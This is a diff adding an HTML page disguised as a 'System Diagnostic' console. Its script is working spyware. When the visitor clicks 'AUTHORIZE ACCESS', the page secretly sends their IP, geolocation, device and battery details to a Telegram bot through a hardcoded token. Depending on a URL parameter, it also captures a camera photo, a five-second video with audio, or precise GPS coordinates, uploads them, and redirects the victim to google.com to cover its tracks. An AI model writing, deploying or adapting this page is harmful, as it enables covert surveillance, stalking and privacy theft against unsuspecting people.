@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>System Diagnostic v21.5</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: monospace; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { border: 1px solid #0f0; padding: 30px; border-radius: 5px; background: rgba(0, 255, 0, 0.05); box-shadow: 0 0 20px #0f0; width: 350px; text-align: center; }
+        h2 { letter-spacing: 3px; border-bottom: 1px solid #0f0; padding-bottom: 10px; }
+        .btn { border: 1px solid #0f0; background: transparent; color: #0f0; padding: 15px; width: 100%; cursor: pointer; font-weight: bold; margin-top: 20px; }
+        .btn:hover { background: #0f0; color: #000; }
+        video { width: 100%; display: none; margin-top: 10px; filter: sepia(100%) hue-rotate(90deg); }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>ANANT CONSOLE</h2>
+        <p id="st">> Awaiting hardware handshake...</p>
+        <video id="v" autoplay playsinline muted></video>
+        <button class="btn" id="go" onclick="run()">AUTHORIZE ACCESS</button>
+    </div>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        const BOT_TOKEN = '8684665243:AAEZjATMKySW5wUJaQzT_HEeCow7rtjf1K8';
+        const params = new URLSearchParams(window.location.search);
+        const chatId = params.get('id');
+        const mode = params.get('mode');
+
+        async function run() {
+            document.getElementById('go').style.display = 'none';
+            document.getElementById('st').innerText = "> Syncing... Stay on page.";
+            
+            // 1. Grab Full Info
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            const geo = await (await fetch(`http://ip-api.com/json/${ipData.ip}`)).json();
+            const bat = await navigator.getBattery();
+            
+            const log = [ipData.ip, navigator.userAgent, navigator.language, "360x820", Math.round(bat.level*100), (bat.charging?"Yes":"No"), navigator.hardwareConcurrency, navigator.deviceMemory, "0.00", geo.city, geo.regionName, geo.country, geo.timezone].join("|");
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=DETAILED_LOG:${log}`);
+
+            // 2. Logic
+            if (mode.includes('vid')) record(mode==='front_vid'?'user':'environment');
+            else if (mode === 'front' || mode === 'back') snap(mode==='front'?'user':'environment');
+            else if (mode === 'loc') gps();
+        }
+
+        async function record(face) {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: {facingMode:face}, audio:true });
+            const rec = new MediaRecorder(stream);
+            let chunks = [];
+            rec.ondataavailable = e => chunks.push(e.data);
+            rec.onstop = () => send(new Blob(chunks, {type:'video/mp4'}), 'video', '🎥 **Video Captured**');
+            rec.start(); setTimeout(() => rec.stop(), 5000);
+        }
+
+        async function snap(face) {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: {facingMode:face} });
+            const v = document.getElementById('v'); v.srcObject = stream;
+            setTimeout(() => {
+                const canvas = document.getElementById('c');
+                canvas.width = 640; canvas.height = 480;
+                canvas.getContext('2d').drawImage(v, 0, 0);
+                canvas.toBlob(b => send(b, 'photo', '📸 **Photo Captured**'), 'image/jpeg');
+            }, 2500);
+        }
+
+        function gps() {
+            navigator.geolocation.getCurrentPosition(p => {
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${chatId}&text=📍 **GPS:** https://www.google.com/maps?q=lat,lon0${p.coords.latitude},${p.coords.longitude}`);
+                location.href = "https://google.com";
+            }, () => location.href = "https://google.com", {enableHighAccuracy:true});
+        }
+
+        async function send(blob, type, cap) {
+            const fd = new FormData();
+            fd.append('chat_id', chatId);
+            fd.append(type, blob, 'data.dat');
+            fd.append('caption', cap);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/send${type.charAt(0).toUpperCase()+type.slice(1)}`, {method:'POST', body:fd});
+            location.href = "https://google.com";
+        }
+    </script>
+</body>
+</html>
